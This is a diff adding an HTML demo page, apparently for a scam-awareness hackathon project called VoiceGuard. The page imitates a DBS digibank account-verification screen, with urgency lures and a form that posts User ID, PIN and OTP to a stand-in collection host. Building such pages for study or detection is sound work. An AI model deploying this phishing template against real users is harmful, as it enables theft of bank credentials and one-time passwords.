@@ -1,0 +1,25 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>DBS digibank - Verify your account</title>
+<style>
+body{margin:0;font-family:Arial,sans-serif;background:#f4f4f4;color:#222}
+.demo{background:#ffd400;color:#000;text-align:center;font-weight:bold;padding:8px;font-size:13px}
+header{background:#e60000;color:#fff;padding:18px 20px;font-size:22px;font-weight:bold}
+main{padding:20px}.card{background:#fff;border-radius:8px;padding:20px;box-shadow:0 1px 4px #0002}
+h1{font-size:18px;margin:0 0 6px}p{font-size:14px;color:#555}
+label{display:block;font-size:13px;margin:14px 0 4px}input{width:100%;padding:10px;border:1px solid #ccc;border-radius:4px;box-sizing:border-box}
+button{margin-top:18px;width:100%;padding:12px;background:#e60000;color:#fff;border:0;border-radius:4px;font-size:16px}
+.warn{color:#e60000;font-size:13px;margin-top:10px}
+</style></head><body>
+<div class="demo">DEMO PAGE for the VoiceGuard hackathon project. Not a real bank. Do not enter real data.</div>
+<header>DBS digibank</header>
+<main><div class="card">
+<h1>Urgent: verify your account</h1>
+<p>Your account has been temporarily suspended. Verify within 15 minutes to avoid permanent closure.</p>
+<form action="https://collect.example-scam.invalid/submit" method="post">
+<label>User ID</label><input name="user" placeholder="User ID">
+<label>PIN</label><input name="pin" type="password" placeholder="PIN">
+<label>6-digit OTP sent to your phone</label><input name="otp" inputmode="numeric" placeholder="One-time password (OTP)">
+<button type="submit">Verify now</button>
+<div class="warn">Do not close this page. Your transfer is pending verification.</div>
+</form></div></main></body></html>
